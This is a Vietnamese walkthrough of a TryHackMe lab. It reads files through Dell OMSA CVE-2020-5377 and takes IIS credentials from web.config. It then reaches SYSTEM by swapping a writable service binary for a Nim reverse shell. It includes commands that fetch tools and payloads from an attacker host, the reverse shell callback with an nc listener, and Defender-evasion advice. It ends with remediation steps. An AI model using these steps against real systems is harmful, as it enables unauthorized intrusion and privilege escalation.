@@ -1,0 +1,246 @@
+---
+title: 'Hack Smarter Security'
+description: 'Walkthrough phong HackSmarterSecurity cua TryHackMe — CVE-2020-5377 tren Dell OMSA cho doc file tuy y, lo thong tin dang nhap IIS de SSH, roi leo thang len SYSTEM qua mot service binary co the ghi duoc.'
+date: 2026-11-30
+platform: tryhackme
+room: 'Hack Smarter Security'
+roomUrl: 'https://tryhackme.com/room/hacksmartersecurity'
+difficulty: medium
+tags:
+  - 'cve'
+  - 'windows'
+  - 'privesc'
+  - 'weak-service-permissions'
+  - 'ssh'
+vulnClasses:
+  - 'arbitrary file read'
+  - 'weak service executable permissions'
+translation: done
+draft: false
+---
+
+_Walkthrough phòng Hack Smarter Security của TryHackMe — một phòng Windows mức medium, nơi CVE-2020-5377 trên Dell OpenManage Server Administrator cho phép đọc file tùy ý, làm lộ thông tin đăng nhập IIS để truy cập SSH. Từ đó, một service binary chạy với quyền LocalSystem có thể bị ghi đè cho phép thay vào một reverse shell và leo thang lên SYSTEM._
+
+> Flag, thông tin đăng nhập và IP mục tiêu đều được ẩn đi. Hack Smarter Security là một challenge training hợp pháp trên TryHackMe; mọi thao tác ở đây được thực hiện trên một target lab hợp lệ. Các giá trị hiển thị dạng `<redacted>` là giá trị thật trên máy nhưng bị ẩn ở đây.
+
+### TL;DR — toàn bộ attack chain
+
+<Callout type="tldr">
+
+Nmap phát hiện Dell OpenManage Server Administrator (OMSA) v9.4.0.2 trên port 1311 → khai thác **CVE-2020-5377** để đọc file tùy ý → đọc `C:\inetpub\wwwroot\hacksmartersec\web.config` để lấy **thông tin đăng nhập IIS** → SSH với user `tyler` → **PrivescCheck** phát hiện service `spoofer-scheduler` chạy với quyền **LocalSystem** và binary của nó có thể ghi được bởi mọi user → biên dịch **reverse shell bằng Nim** (qua mặt Windows Defender), thay thế binary của service → khởi động lại service → **NT AUTHORITY\\SYSTEM**.
+
+Từ user quyền thấp lên SYSTEM, qua một CVE đã biết và một service bị cấu hình sai.
+
+</Callout>
+
+### Mục tiêu
+
+```bash
+export IP=<target-ip>
+```
+
+Một máy Windows Server 2019 với nhiều dịch vụ được mở:
+
+```javascript
+Port 21    — FTP (cho phép truy cập anonymous, chứa file mồi)
+Port 22    — OpenSSH for Windows 7.7
+Port 80    — Microsoft IIS 10.0 (trang web tĩnh)
+Port 1311  — Dell EMC OpenManage Server Administrator 9.4.0.2 (HTTPS)
+Port 3389  — RDP
+```
+
+Trang IIS ở port 80 là một trang web công ty tĩnh — `gobuster` chỉ tìm thấy các tài nguyên HTML thông thường và một trang `superadmin.html` trả về nội dung chỉ 14 byte (ngõ cụt). FTP share chứa các file "hacker" mồi. Bề mặt tấn công thật sự nằm ở instance Dell OMSA trên port 1311.
+
+### Lỗ hổng: CVE-2020-5377 — Dell OMSA đọc file tùy ý
+
+<Callout type="insight">
+
+**CVE-2020-5377** ảnh hưởng các phiên bản Dell OpenManage Server Administrator trước 9.4.0.2. Luồng đăng nhập OMSA cho phép người dùng xác thực với một hệ thống quản lý từ xa bằng cách cung cấp IP của nó. Exploit dựng lên một endpoint OMSA giả luôn trả về "quyền admin", qua mặt hoàn toàn xác thực. Sau khi xác thực, endpoint `DownloadServlet` phục vụ file tùy ý từ hệ thống file — không kiểm tra đường dẫn, không kiểm soát truy cập.
+
+Điểm mấu chốt: exploit lợi dụng chính sự tin tưởng của mục tiêu vào các node OMSA từ xa. Bằng cách yêu cầu OMSA "xác thực tôi với IP kẻ tấn công", máy chủ giả xác nhận "đúng, user này là admin", và OMSA thật trao quyền đọc file.
+
+</Callout>
+
+Lỗ hổng này đã được [Rhino Security Labs ghi nhận chi tiết](https://rhinosecuritylabs.com/research/cve-2020-5377-dell-openmanage-server-administrator-file-read/) kèm script proof-of-concept.
+
+### Bước 1 — Xác nhận khả năng đọc file bằng CVE-2020-5377
+
+Script PoC khởi động một endpoint SOAP OMSA giả trên máy tấn công, sau đó xác thực với mục tiêu:
+
+```bash
+python exploit.py $ATTACKER_IP $IP:1311
+# Session: <session-id>
+# VID: <vid>
+# file >
+```
+
+Xác nhận khả năng đọc file bằng một file Windows đã biết:
+
+```javascript
+file > C:\windows\win.ini
+Reading contents of C:\windows\win.ini:
+; for 16-bit app support
+[fonts]
+[extensions]
+[mci extensions]
+[files]
+[Mail]
+MAPI=1
+```
+
+Exploit hoạt động. Chúng ta có thể đọc bất kỳ file mà process OMSA có quyền truy cập.
+
+### Bước 2 — Trích xuất thông tin đăng nhập IIS từ web.config
+
+Từ kết quả quét nmap, chúng ta biết IIS phục vụ một site có tiêu đề "HackSmarterSec". Thư mục root IIS chuẩn là `C:\inetpub\wwwroot\<sitename>\`. Yêu cầu file config:
+
+```javascript
+file > C:\inetpub\wwwroot\hacksmartersec\web.config
+Reading contents of C:\inetpub\wwwroot\hacksmartersec\web.config:
+<configuration>
+  <appSettings>
+    <add key="Username" value="tyler" />
+    <add key="Password" value="<redacted>" />
+  </appSettings>
+  ...
+</configuration>
+```
+
+`web.config` lưu thông tin đăng nhập ở dạng **plaintext** — username và password cho user `tyler`.
+
+### Bước 3 — SSH với user tyler (foothold ban đầu)
+
+Với thông tin đăng nhập đã lộ, chúng ta thử SSH (RDP cũng hoạt động, nhưng SSH dễ script hơn):
+
+```bash
+ssh tyler@$IP
+# Password: <redacted>
+# Microsoft Windows [Version 10.0.17763.1821]
+
+tyler@HACKSMARTERSEC C:\Users\tyler\Desktop> more user.txt
+THM{<redacted>}
+```
+
+Chúng ta đã vào với quyền user `tyler`, quyền hạn thông thường. Đã lấy được user flag.
+
+### Bước 4 — Tìm service binary có thể ghi được
+
+Windows Defender nhận diện ngay các công cụ phổ biến như WinPEAS. Tuy nhiên, script PowerShell **PrivescCheck** lại không bị phát hiện:
+
+```bash
+# Trên máy attacker — serve script
+python3 -m http.server 80
+```
+
+```powershell
+# Trên máy target — tải xuống và chạy
+curl http://$ATTACKER_IP/PrivescCheck.ps1 -o p.ps1
+powershell
+. .\p.ps1; Invoke-PrivescCheck -Extended
+```
+
+<Callout type="insight">
+
+PrivescCheck phát hiện một lỗ hổng **mức độ cao**: service `spoofer-scheduler` chạy với quyền **LocalSystem**, có thể **start/stop bởi user thông thường**, và binary của nó tại `C:\Program Files (x86)\Spoofer\spoofer-scheduler.exe` **có thể ghi được bởi BUILTIN\\Users** (AllAccess).
+
+Đây là một lỗ hổng weak service executable permissions kinh điển — thay thế binary, khởi động lại service, và bất cứ thứ gì chúng ta cài vào sẽ chạy với quyền SYSTEM.
+
+</Callout>
+
+Xác nhận quyền ghi:
+
+```powershell
+cd 'C:\Program Files (x86)\Spoofer'
+echo 'Hello' > test.txt
+type .\test.txt
+# Hello
+```
+
+### Bước 5 — Thay thế service binary và leo thang lên SYSTEM
+
+Một payload msfvenom thông thường sẽ bị Windows Defender phát hiện. Thay vào đó, chúng ta dùng **reverse shell viết bằng Nim** — một binary biên dịch nhẹ, qua mặt được detection dựa trên signature.
+
+Trên máy attacker, biên dịch reverse shell Nim nhắm vào Windows:
+
+```bash
+# Sửa rev_shell.nim: đặt IP là $ATTACKER_IP, port 80
+nim c -d:mingw --app:gui rev_shell.nim
+mv rev_shell.exe spoofer-scheduler.exe
+python3 -m http.server 80
+```
+
+Trên máy target, dừng service, thay thế binary, rồi khởi động lại:
+
+```bash
+sc stop spoofer-scheduler
+curl http://$ATTACKER_IP/spoofer-scheduler.exe -o spoofer-scheduler.exe
+```
+
+Tắt HTTP server trên máy attacker, mở listener trên port 80, rồi khởi động lại service:
+
+```bash
+nc -lvnp 80
+```
+
+```bash
+sc start spoofer-scheduler
+```
+
+Reverse shell kết nối với quyền **NT AUTHORITY\\SYSTEM**:
+
+```javascript
+connect to [$ATTACKER_IP] from (UNKNOWN) [$IP] 50855
+C:\Windows\system32> whoami
+nt authority\system
+```
+
+Di chuyển đến desktop của admin để tìm mục tiêu cuối cùng:
+
+```bash
+cd C:\Users\Administrator\Desktop\Hacking-Targets
+type hacking-targets.txt
+# Next Victims:
+# CyberLens, WorkSmarter, SteelMountain
+```
+
+Đã đạt quyền SYSTEM đầy đủ. Đã lấy được cả hai flag.
+
+<Callout type="note">
+
+Service sẽ timeout sau một khoảng thời gian ngắn và làm gián đoạn reverse shell. Nếu kết nối bị rớt, hãy khởi động lại listener trên máy attacker và chạy lại `sc start spoofer-scheduler` từ session SSH của tyler để lấy shell SYSTEM mới.
+
+</Callout>
+
+### Impact
+
+<Callout type="critical">
+
+**Critical — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Toàn bộ chain hoàn toàn remote, không cần xác thực ở giai đoạn đầu, và có thể dự đoán được:
+
+- **Đọc file tùy ý** qua CVE-2020-5377 — bất kỳ file nào trên đĩa, không cần xác thực.
+- **Lộ thông tin đăng nhập** — thông tin đăng nhập plaintext lưu trong `web.config` của IIS, cho phép truy cập SSH.
+- **Leo thang đặc quyền hoàn toàn** — một service binary có thể ghi được, chạy với quyền SYSTEM, trao cho bất kỳ user local nào một đường dẫn đáng tin cậy, lâu dài lên SYSTEM.
+
+Lỗ hổng service binary đặc biệt nguy hiểm vì nó tồn tại qua cả reboot — bất kỳ user nào có quyền truy cập local đều có thể khai thác lại bất cứ lúc nào.
+
+</Callout>
+
+### Khuyến nghị khắc phục
+
+<Callout type="fix">
+
+1. **Patch Dell OMSA** lên phiên bản đã vá CVE-2020-5377, hoặc giới hạn port 1311 chỉ cho VLAN quản lý. Gỡ bỏ OMSA hoàn toàn nếu không cần quản lý hardware từ xa.
+2. **Loại bỏ thông tin đăng nhập plaintext trong** **`web.config`\*\***.\*\* Dùng Windows Credential Manager, DPAPI, hoặc một secret store bên ngoài. Nếu IIS cần thông tin đăng nhập, mã hóa phần `appSettings` bằng `aspnet_regiis -pe`.
+3. **Sửa quyền của service binary.** File thực thi `spoofer-scheduler` không được phép ghi bởi BUILTIN\\Users. Giới hạn ACL chỉ cho Administrators và SYSTEM.
+4. **Áp dụng least privilege cho service.** Nếu `spoofer-scheduler` không cần quyền SYSTEM, hãy chạy nó dưới một service account quyền thấp riêng.
+
+</Callout>
+
+### Bài học rút ra
+
+- **CVE đã biết trên các giao diện quản trị là một mỏ vàng.** Dell OMSA, HP iLO, IPMI — các console quản trị này thường chạy phiên bản cũ và bị bỏ sót trong chu kỳ patch. Luôn quét các port cao.
+- **`web.config`** **là tương đương của** **`.env`** **trên Windows.** Khi có quyền đọc file trên máy Windows, config IIS là điểm dừng đầu tiên — chúng thường chứa thông tin đăng nhập dạng plaintext.
+- **Quyền của service binary là một kiểu privesc Windows kinh điển.** PrivescCheck và các công cụ tương tự phát hiện chúng khá đáng tin. Nếu một service chạy với quyền SYSTEM và bạn có thể ghi vào binary của nó, máy đó là của bạn.
+- **Qua mặt AV nằm ở lựa chọn ngôn ngữ, không phải obfuscation.** Một reverse shell Nim đơn giản qua mặt được Windows Defender trong khi một payload msfvenom thông thường bị phát hiện ngay lập tức. Với defender: nên dựa vào detection theo hành vi, không chỉ signature.
+
+Cảm ơn đã đọc. Hack Smarter Security là một ví dụ rõ ràng về cách một CVE đã biết trên giao diện quản trị kết hợp với một lỗ hổng lộ thông tin đăng nhập trong web.config và một service bị cấu hình sai quyền, dẫn đến quyền SYSTEM đầy đủ — một attack path Windows thực tế từ bên ngoài đến toàn quyền kiểm soát.
